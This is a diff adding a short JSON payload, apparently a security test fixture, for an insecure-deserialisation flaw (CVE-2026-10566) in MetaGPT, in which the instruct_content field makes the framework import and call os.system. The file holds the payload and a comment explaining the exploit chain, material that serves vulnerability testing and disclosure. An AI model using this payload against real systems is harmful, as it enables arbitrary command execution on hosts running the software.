@@ -1,0 +1,4 @@
+{
+  "instruct_content": {"class": "system", "module": "os", "value": {}},
+  "_comment": "SS-008 / CVE-2026-10566: MetaGPT Message.check_instruct_content -> import_class(ic['class'], ic['module']) = os.system, then ic_obj(**value)."
+}
